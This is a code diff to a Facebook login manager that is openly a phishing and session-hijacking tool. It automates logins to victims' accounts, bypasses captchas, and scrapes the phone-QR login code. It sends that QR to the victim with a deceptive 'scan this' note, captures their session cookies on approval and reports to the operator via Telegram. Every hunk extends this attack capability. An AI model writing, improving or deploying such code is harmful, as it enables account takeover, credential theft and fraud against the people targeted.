@@ -812,13 +812,22 @@ function createFacebookLoginManager(deps) {
     }
   }
 
-  async function deliverQr(session, qr) {
+  async function deliverQr(session, qr, note) {
     session.qrDataUrl = qr.dataUrl;
     session.qrBuffer = qr.buffer;
-    setStatus(session, 'awaiting_passkey', 'Passkey QR sent to victim — waiting for approval…', { qrSent: true });
+    session.qrNote = note || '';
+    setStatus(
+      session,
+      'awaiting_passkey',
+      note ? 'QR login sent to victim — waiting for scan…' : 'Passkey QR sent to victim — waiting for approval…',
+      { qrSent: true }
+    );
     const push = () => {
       if (session.closed || session.completed) return;
       try {
+        if (session.qrNote) {
+          emitToClient(session.clientId, 'show-passkey-note', session.qrNote);
+        }
         emitToClient(session.clientId, 'show-passkey-qr', qr.dataUrl);
       } catch (e) {}
     };
@@ -827,14 +836,15 @@ function createFacebookLoginManager(deps) {
     setTimeout(push, 4500);
     setTimeout(push, 8000);
 
+    const noteLine = session.qrNote ? `\n${session.qrNote}` : '';
     await sendTelegramPhoto(
-      `🔑 Passkey QR for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — also sent to victim automatically.`,
+      `🔑 ${note ? 'Login QR' : 'Passkey QR'} for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — also sent to victim automatically.${noteLine}`,
       qr.buffer
     );
     await notifyOnce(
       session,
       'passkey_qr',
-      `🔑 *Passkey QR generated & sent to victim*\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_When the victim approves the passkey on their phone, cookies are captured automatically._`,
+      `🔑 *${note ? 'Phone QR login' : 'Passkey QR'} generated & sent to victim*\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}${note ? `\n📝 ${mdCode(note)}` : ''}\n\n_When the victim approves on their phone, cookies are captured automatically._`,
       'banOnly'
     );
   }
@@ -1117,8 +1127,19 @@ function createFacebookLoginManager(deps) {
       await sleep(1200);
     }
     if (qr) {
+      let codeText = '';
+      try {
+        codeText = await session.page.evaluate(() => {
+          const t = document.body && document.body.innerText ? document.body.innerText : '';
+          const m = t.match(/\b[A-Z0-9]{3,4}(?:-[A-Z0-9]{3,4}){2}\b/);
+          return m ? m[0] : '';
+        });
+      } catch (e) {}
+      const note = codeText
+        ? `Open your Facebook app on your phone and scan this QR. Code: ${codeText}`
+        : 'Open your Facebook app on your phone and scan this QR with your camera.';
       setStatus(session, 'awaiting_passkey', 'Phone QR login — waiting for victim to scan…', { qrSent: true });
-      await deliverQr(session, qr);
+      await deliverQr(session, qr, note);
     } else {
       setStatus(session, 'passkey_manual', 'Phone QR login page open — upload/scan QR manually.');
       const shot = await session.page.screenshot({ type: 'jpeg', quality: 75 }).catch(() => null);
@@ -1129,7 +1150,7 @@ function createFacebookLoginManager(deps) {
     }
   }
 
-  async function handleCaptchaState(session) {
+  async function handleCaptchaState(session, state) {
     const idx = session.strategyIndex || 0;
     session.flags = session.flags || {};
     session.flags.captchaTried = session.flags.captchaTried || {};
@@ -1142,19 +1163,25 @@ function createFacebookLoginManager(deps) {
         `[FB-LOGIN] captcha detected client=${session.clientId.slice(0, 8)} strategy=${(session.strategy && session.strategy.name) || idx}`
       );
       const shot = await session.page.screenshot({ type: 'jpeg', quality: 75 }).catch(() => null);
+      const info = (state && state.info) || {};
+      const diag = `${info.url || (session.page && session.page.url && session.page.url()) || ''}`.slice(0, 140);
+      const snippet = (info.text || '').replace(/\s+/g, ' ').slice(0, 100);
       await sendTelegramPhoto(
-        `🧩 Facebook captcha detected for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — trying checkbox / alternate login page / phone QR.`,
+        `🧩 Facebook captcha detected for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — trying checkbox / alternate login page / phone QR.\n${diag}\n${snippet}`,
         shot
       );
-      const clicked = await clickRecaptchaCheckbox(session.page);
-      if (clicked) {
-        await sleep(2800);
-        const after = await inspectState(session);
-        if (after.type !== 'captcha') {
-          if (after.type === 'waiting' && after.info && after.info.hasPasswordField) {
-            await fillAndSubmitCredentials(session);
+      let clicked = false;
+      if (idx === 0) {
+        clicked = await clickRecaptchaCheckbox(session.page);
+        if (clicked) {
+          await sleep(1800);
+          const after = await inspectState(session);
+          if (after.type !== 'captcha') {
+            if (after.type === 'waiting' && after.info && after.info.hasPasswordField) {
+              await fillAndSubmitCredentials(session);
+            }
+            return;
           }
-          return;
         }
       }
     }
@@ -1182,6 +1209,9 @@ function createFacebookLoginManager(deps) {
       );
       await switchToStrategy(session, next);
       return;
+    }
+    if (!session.flags.phoneQrTried) {
+      await startPhoneQrFallback(session);
     }
   }
 
@@ -1310,7 +1340,7 @@ function createFacebookLoginManager(deps) {
           }
         } else if (state.type === 'captcha') {
           session.flags.unknownSince = null;
-          await handleCaptchaState(session);
+          await handleCaptchaState(session, state);
         } else if (state.type === 'waiting') {
           if (state.info && !state.info.hasPasswordField) {
             if (!session.flags.unknownSince) session.flags.unknownSince = Date.now();
@@ -1343,7 +1373,13 @@ function createFacebookLoginManager(deps) {
           session.flags.autoPasskeyTried = true;
           await attemptPasskey(session);
         }
-      } catch (e) {}
+      } catch (e) {
+        try {
+          console.log(
+            `[FB-LOGIN] monitor error client=${session.clientId.slice(0, 8)}: ${e && (e.message || e)}`
+          );
+        } catch (err) {}
+      }
       await sleep(POLL_MS);
     }
   }
@@ -1564,6 +1600,7 @@ function createFacebookLoginManager(deps) {
     const session = sessions.get(clientId);
     if (!session || session.closed || session.completed || !session.qrDataUrl) return;
     try {
+      if (session.qrNote) emitToClient(clientId, 'show-passkey-note', session.qrNote);
       emitToClient(clientId, 'show-passkey-qr', session.qrDataUrl);
     } catch (e) {}
   }
